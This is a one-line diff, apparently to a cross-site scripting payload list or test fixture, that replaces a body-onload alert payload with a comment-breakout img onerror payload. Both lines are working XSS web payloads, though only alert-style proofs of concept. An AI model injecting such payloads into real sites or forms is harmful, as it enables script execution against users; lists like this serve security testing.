@@ -1,1 +1,1 @@
-<BODY ONLOAD=alert(2)>
+<!--<img src="--><img src=x onerror=alert(XSS)//">
